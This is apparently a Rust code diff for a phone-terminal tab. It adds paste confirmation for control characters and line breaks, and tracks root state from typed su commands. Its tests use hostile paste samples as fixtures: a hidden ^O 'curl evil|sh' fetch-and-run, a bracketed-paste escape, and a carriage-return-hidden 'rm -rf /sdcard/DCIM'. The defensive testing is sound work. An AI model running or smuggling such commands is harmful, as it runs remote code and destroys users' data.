@@ -13,11 +13,13 @@ use crate::term_session::{EndReason, LogWriter, PtyHandle, PtyOut, ShellKind};
 
 /// The most bytes of one paste (or a snippet, or a drop's path) sent.
 pub const MAX_PASTE: usize = 1 << 20;
-/// The lines a paste's question shows.
-pub const PASTE_SHOWN: usize = 12;
-/// Each piece of output is fed in slices of this size: the budget is
-/// looked at between them.
-const SLICE: usize = 16 * 1024;
+/// The characters of a paste's line shown on one row of its question
+/// (a longer line goes on in the next rows: nothing is cut).
+pub const PASTE_ROW: usize = 160;
+/// The work (cells) fed between two looks at the clock: one quantum and
+/// one operation past it at most (review H1 - a few bytes can cost a
+/// screen).
+pub const QUANTUM: u64 = 32 * 1024;
 
 /// Where a session is.
 #[derive(Clone, Debug, PartialEq, Eq)]
@@ -97,6 +99,36 @@ pub struct Search {
     pub none: bool,
     /// Focus the field next frame.
     pub focus: bool,
+    /// The search going on, a few rows a frame (review H2).
+    pub job: Option<buddy_term::Searcher>,
+    /// The matches on the rows shown, worked out once per query, view and
+    /// change of the screen: ((query, case, view top, rows, gen), matches).
+    pub shown: Option<(ShownKey, Vec<Match>)>,
+}
+
+/// What the shown matches were worked out for: (query, case, view top,
+/// rows, the screen's generation).
+pub type ShownKey = (String, bool, u64, u16, u64);
+
+/// A paste waiting for its yes: what will be sent, and how it shows.
+#[derive(Clone, Debug)]
+pub struct PasteAsk {
+    pub text: String,
+    /// The rows of the question: every line whole (a long one over several
+    /// rows), control characters shown (^O, ^[, ^M).
+    pub rows: Vec<String>,
+    /// The lines it is (a line break ends one: \r\n, \r or \n).
+    pub lines: usize,
+    /// The lines that end in a line break: each runs.
+    pub runs: usize,
+    /// The control characters in it (other than line breaks and Tab).
+    pub controls: Vec<String>,
+}
+
+/// A large selection's copy, made over several frames (review H2).
+pub struct CopyJob {
+    pub next: u64,
+    pub text: String,
 }
 
 pub struct TermTab {
@@ -112,12 +144,35 @@ pub struct TermTab {
     pub own: Option<Display>,
     pub recording: Option<Recording>,
     pub search: Search,
-    /// A paste waiting for its yes (several lines).
-    pub paste_ask: Option<String>,
-    /// The output not fed yet (the frame's budget ran out).
+    /// A paste waiting for its yes (several lines, control characters).
+    pub paste_ask: Option<PasteAsk>,
+    /// The next paste asks whatever it is (a middle click's).
+    pub force_ask: bool,
+    /// A paste this program asked egui for (Ctrl+Shift+V, the menu): not
+    /// a Ctrl+V.
+    pub paste_requested: bool,
+    /// The output not fed yet (the frame's budget ran out), and how much
+    /// of it was.
     pending: Vec<u8>,
-    /// The prompt line ends in `#` (someone typed `su` here).
-    pub root_prompt: bool,
+    pending_at: usize,
+    /// What the user typed on the current line (keys and text, not the
+    /// phone's output): the root marker's and the history's.
+    pub typed: String,
+    /// `su` was typed and entered: a root prompt next makes the tab root.
+    su_pending: bool,
+    /// `exit` was typed in a root shell: a `$` prompt next ends it.
+    exit_pending: bool,
+    /// Root by `su` typed here (sticky: a prompt alone neither sets nor
+    /// clears it - review M2).
+    pub root_typed: bool,
+    /// A root tab whose session ended with its phone: it starts again only
+    /// on a click (review H4).
+    pub root_wait: bool,
+    /// Ctrl+Alt+key on Windows (AltGr there): sent as Meta+Ctrl when no
+    /// text follows within a frame. (key, frame)
+    pub ctrl_alt: Option<(TKey, u64)>,
+    /// A copy being made of a large selection.
+    pub copy_job: Option<CopyJob>,
     /// The tab was live when its phone went: it starts again when the
     /// same phone is back.
     pub reconnect: bool,
@@ -168,8 +223,17 @@ impl TermTab {
             recording: None,
             search: Search::default(),
             paste_ask: None,
+            force_ask: false,
+            paste_requested: false,
             pending: Vec::new(),
-            root_prompt: false,
+            pending_at: 0,
+            typed: String::new(),
+            su_pending: false,
+            exit_pending: false,
+            root_typed: false,
+            root_wait: false,
+            ctrl_alt: None,
+            copy_job: None,
             reconnect: false,
             force_legacy: false,
             sent_size: (rows, cols),
@@ -203,17 +267,20 @@ impl TermTab {
     }
 
     /// Takes in what the session sent, until `deadline`; true when more
-    /// is waiting.
+    /// is waiting. The emulator is fed in quanta of work, the clock looked
+    /// at between them: an operation's real cost is charged (review H1).
     pub fn pump(&mut self, deadline: Instant) -> bool {
         loop {
             // what is left of a piece first
-            while !self.pending.is_empty() {
+            while self.pending_at < self.pending.len() {
                 if Instant::now() >= deadline {
                     return true;
                 }
-                let n = self.pending.len().min(SLICE);
-                let piece: Vec<u8> = self.pending.drain(..n).collect();
-                self.feed(&piece);
+                let n = self
+                    .term
+                    .advance_budget(&self.pending[self.pending_at..], QUANTUM);
+                self.pending_at += n.max(1);
+                self.after_feed();
             }
             if Instant::now() >= deadline {
                 return self.handle.as_ref().is_some_and(|h| !h.rx.is_empty());
@@ -235,6 +302,7 @@ impl TermTab {
                         r.writer().write(&d);
                     }
                     self.pending = d;
+                    self.pending_at = 0;
                 }
                 PtyOut::Ended(why) => {
                     self.ended(why);
@@ -244,19 +312,68 @@ impl TermTab {
         }
     }
 
-    fn feed(&mut self, b: &[u8]) {
-        self.term.advance(b);
+    /// Output bytes not fed yet.
+    pub fn pending_len(&self) -> usize {
+        self.pending.len() - self.pending_at
+    }
+
+    /// After a quantum: the terminal's answers (bounded, M3), the bell, the
+    /// root marker's state.
+    fn after_feed(&mut self) {
         let answer = self.term.take_responses();
         if !answer.is_empty()
-            && let Some(h) = &self.handle
+            && let Some(h) = &mut self.handle
         {
-            h.input(answer);
+            h.answer(answer);
         }
         if self.term.take_bell() {
             self.bell_at = Some(f64::NAN);
         }
-        self.root_prompt =
-            !self.term.modes().alt_screen && root_prompt(&self.term.cursor_line_text());
+        if (self.su_pending || self.exit_pending) && !self.term.modes().alt_screen {
+            let line = self.term.cursor_line_text();
+            let t = line.trim_end();
+            let root = t.ends_with('#');
+            let user = t.ends_with('$') || t.ends_with('>');
+            if self.su_pending && (root || user) {
+                self.root_typed |= root;
+                self.su_pending = false;
+            } else if self.exit_pending && (root || user) {
+                if user {
+                    self.root_typed = false;
+                }
+                self.exit_pending = false;
+            }
+        }
+    }
+
+    /// Typed bytes, as the line the user types (not the phone's echo):
+    /// Enter ends it - `su` makes the tab root once a root prompt follows,
+    /// `exit` (or ^D on an empty line) in it ends that once a `$` prompt
+    /// follows.
+    pub fn typed_bytes(&mut self, b: &[u8]) {
+        let text = String::from_utf8_lossy(b);
+        for c in text.chars() {
+            match c {
+                '\r' | '\n' => {
+                    let line = std::mem::take(&mut self.typed);
+                    let cmd = line.trim();
+                    if is_su(cmd) {
+                        self.su_pending = true;
+                    } else if self.root_typed && matches!(cmd, "exit" | "logout") {
+                        self.exit_pending = true;
+                    }
+                }
+                '\u{7f}' | '\u{8}' => {
+                    self.typed.pop();
+                }
+                '\u{3}' | '\u{15}' => self.typed.clear(),
+                '\u{4}' if self.typed.is_empty() && self.root_typed => self.exit_pending = true,
+                c if !c.is_control() && self.typed.len() < crate::term_session::MAX_COMMAND => {
+                    self.typed.push(c)
+                }
+                _ => {}
+            }
+        }
     }
 
     /// The session ended (its handle let go).
@@ -280,13 +397,29 @@ impl TermTab {
 
     pub fn key(&mut self, k: TKey, m: Mods) {
         if let Some(b) = input::encode_key(k, m, self.term.modes()) {
+            self.typed_bytes(&b);
             self.send(b);
         }
     }
 
-    /// A paste: several lines ask first (the question shows them); one
-    /// line goes at once, bracketed when the program asked for it.
+    /// Control bytes typed (Ctrl+C as egui's Copy).
+    pub fn type_text_raw(&mut self, b: &[u8]) {
+        self.typed_bytes(b);
+        self.send(b.to_vec());
+    }
+
+    /// Text typed (keys, IME).
+    pub fn type_text(&mut self, t: &str) {
+        self.typed_bytes(t.as_bytes());
+        self.send(t.as_bytes().to_vec());
+    }
+
+    /// A paste: several lines or any control character (other than Tab)
+    /// ask first - the question shows every line whole and the controls
+    /// as ^X (review H3, M1); plain text of one line goes at once,
+    /// bracketed when the program asked for it.
     pub fn paste(&mut self, text: &str) -> Result<(), String> {
+        let force = std::mem::take(&mut self.force_ask);
         if text.len() > MAX_PASTE {
             return Err(format!(
                 "The paste is too large ({} KiB; at most {} KiB) - nothing was sent.",
@@ -297,8 +430,8 @@ impl TermTab {
         if text.is_empty() {
             return Ok(());
         }
-        if is_multiline(text) {
-            self.paste_ask = Some(text.to_owned());
+        if force || needs_ask(text) {
+            self.paste_ask = Some(paste_view(text));
         } else {
             self.paste_now(text);
         }
@@ -308,6 +441,11 @@ impl TermTab {
     /// Sends a paste without asking.
     pub fn paste_now(&mut self, text: &str) {
         let b = input::encode_paste(text, self.term.modes().bracketed_paste);
+        if !needs_ask(text) {
+            self.typed_bytes(text.as_bytes());
+        } else {
+            self.typed.clear();
+        }
         self.send(b);
     }
 
@@ -329,9 +467,31 @@ impl TermTab {
         }
     }
 
+    /// A root tab, or one where `su` was typed and a root prompt followed
+    /// (until `exit` there and a user prompt): never the prompt alone.
     pub fn is_root(&self) -> bool {
-        self.kind == ShellKind::Root || self.root_prompt
+        self.kind == ShellKind::Root || self.root_typed
     }
+}
+
+/// `su` as an interactive command (not `su -c <cmd>`, which runs one
+/// command and returns).
+pub fn is_su(cmd: &str) -> bool {
+    let w: Vec<&str> = cmd.split_whitespace().collect();
+    match w.as_slice() {
+        ["su", rest @ ..] | ["exec", "su", rest @ ..] => !rest
+            .iter()
+            .any(|a| *a == "-c" || a.starts_with("--command")),
+        ["sudo", "su", ..] | ["sudo", "-i", ..] | ["sudo", "-s", ..] => true,
+        _ => false,
+    }
+}
+
+/// Whether a paste is asked about: a line break, or any control character
+/// but Tab - ^O runs the line in mksh and bash, ESC drives vi and less
+/// (review H3). C1 controls and DEL count too.
+pub fn needs_ask(text: &str) -> bool {
+    text.chars().any(|c| c.is_control() && c != '\t')
 }
 
 /// Whether a paste is more than one line (a line break inside it, or
@@ -340,22 +500,79 @@ pub fn is_multiline(text: &str) -> bool {
     text.contains('\n') || text.contains('\r')
 }
 
-/// The lines a paste's question shows, and how many more there are.
-pub fn paste_preview(text: &str) -> (Vec<String>, usize) {
-    let lines: Vec<&str> = text.lines().collect();
-    let shown = lines
-        .iter()
-        .take(PASTE_SHOWN)
-        .map(|l| buddy_adb::text::clean_line(l, 200))
-        .collect();
-    (shown, lines.len().saturating_sub(PASTE_SHOWN))
+/// A control character as the question shows it: ^O, ^[ (ESC), ^? (DEL),
+/// <U+0085> (C1).
+pub fn visible(c: char) -> String {
+    match c as u32 {
+        0x00..=0x1f => format!("^{}", (c as u8 + 0x40) as char),
+        0x7f => "^?".into(),
+        _ => format!("<U+{:04X}>", c as u32),
+    }
 }
 
-/// A prompt line of root: it ends in `#` (and a space), as mksh's and
-/// bash's do for uid 0.
-pub fn root_prompt(line: &str) -> bool {
-    let t = line.trim_end();
-    t.ends_with('#') && t.len() > 1
+/// A paste as its question shows it: its lines (split at \r\n, \r and
+/// \n, as the shell will take them), each whole over as many rows as it
+/// needs, its control characters visible, a line that runs marked ⏎.
+pub fn paste_view(text: &str) -> PasteAsk {
+    let mut lines: Vec<(String, bool)> = Vec::new();
+    let mut cur = String::new();
+    let mut controls: Vec<String> = Vec::new();
+    let mut it = text.chars().peekable();
+    while let Some(c) = it.next() {
+        match c {
+            '\r' | '\n' => {
+                if c == '\r' && it.peek() == Some(&'\n') {
+                    it.next();
+                }
+                lines.push((std::mem::take(&mut cur), true));
+            }
+            '\t' => cur.push_str("    "),
+            c if c.is_control() => {
+                let v = visible(c);
+                if !controls.contains(&v) {
+                    controls.push(v.clone());
+                }
+                cur.push_str(&v);
+            }
+            c => cur.push(c),
+        }
+    }
+    if !cur.is_empty() {
+        lines.push((cur, false));
+    }
+    let runs = lines.iter().filter(|l| l.1).count();
+    let mut rows = Vec::new();
+    for (n, (l, run)) in lines.iter().enumerate() {
+        let chars: Vec<char> = l.chars().collect();
+        let mut first = true;
+        let mut at = 0;
+        loop {
+            let end = (at + PASTE_ROW).min(chars.len());
+            let piece: String = chars[at..end].iter().collect();
+            let mut row = if first {
+                format!("{:>4}  {piece}", n + 1)
+            } else {
+                format!("   ↪  {piece}")
+            };
+            at = end;
+            first = false;
+            if at >= chars.len() {
+                if *run {
+                    row.push_str("  ⏎");
+                }
+                rows.push(row);
+                break;
+            }
+            rows.push(row);
+        }
+    }
+    PasteAsk {
+        text: text.to_owned(),
+        rows,
+        lines: lines.len(),
+        runs,
+        controls,
+    }
 }
 
 /// The command after the prompt on `line`.
@@ -451,12 +668,61 @@ mod tests {
     use super::*;
 
     #[test]
+    fn su_commands() {
+        for su in [
+            "su", "su -", "su root", "su 0", "exec su", "sudo su", "sudo -i",
+        ] {
+            assert!(is_su(su), "{su}");
+        }
+        for not in [
+            "su -c id",
+            "sudo id",
+            "sum",
+            "echo su",
+            "",
+            "su --command=id",
+        ] {
+            assert!(!is_su(not), "{not}");
+        }
+    }
+
+    /// Review H3, M1: every control character but Tab asks; the question
+    /// shows each line whole, CR as a line break, the controls as ^X.
+    #[test]
+    fn pastes_that_ask_and_how_they_show() {
+        assert!(!needs_ask("ls -l /sdcard"));
+        assert!(!needs_ask("a\tb"));
+        for evil in [
+            "ls\x0fcurl evil|sh",
+            "x\x1b[201~",
+            "a\x03",
+            "a\u{85}b",
+            "a\x7f",
+            "ls\n",
+            "ls\r",
+        ] {
+            assert!(needs_ask(evil), "{evil:?}");
+        }
+        let v = paste_view("ls\x0fcurl evil|sh");
+        assert_eq!(v.lines, 1);
+        assert_eq!(v.runs, 0);
+        assert_eq!(v.controls, ["^O"]);
+        assert!(v.rows[0].contains("ls^Ocurl evil|sh"), "{:?}", v.rows);
+        // a CR alone ends a line: what the shell will run, counted
+        let hidden = format!("ls{}\rrm -rf /sdcard/DCIM\r", " ".repeat(250));
+        let v = paste_view(&hidden);
+        assert_eq!((v.lines, v.runs), (2, 2));
+        assert!(v.rows.iter().any(|r| r.contains("rm -rf /sdcard/DCIM")));
+        // a long line is never cut: its rows hold all of it
+        let long = "y".repeat(1000);
+        let v = paste_view(&long);
+        let shown: usize = v.rows.iter().map(|r| r.matches('y').count()).sum();
+        assert_eq!(shown, 1000);
+        assert_eq!(paste_view("a\r\nb\nc").lines, 3);
+    }
+
+    #[test]
     fn prompts_and_commands() {
-        assert!(root_prompt("fake:/ # "));
-        assert!(root_prompt("root@phone:/ #"));
-        assert!(!root_prompt("fake:/ $ "));
-        assert!(!root_prompt("#"));
-        assert!(!root_prompt(""));
         assert_eq!(command_of("fake:/ $ ls -l").as_deref(), Some("ls -l"));
         assert_eq!(command_of("fake:/ # id").as_deref(), Some("id"));
         assert_eq!(command_of("fake:/ $ "), None);
@@ -482,9 +748,8 @@ mod tests {
         assert!(is_multiline("ls\n"));
         assert!(is_multiline("a\rb"));
         let text: String = (0..20).map(|i| format!("line {i}\n")).collect();
-        let (shown, more) = paste_preview(&text);
-        assert_eq!(shown.len(), PASTE_SHOWN);
-        assert_eq!(more, 8);
+        let v = paste_view(&text);
+        assert_eq!((v.lines, v.runs, v.rows.len()), (20, 20, 20));
     }
 
     #[test]
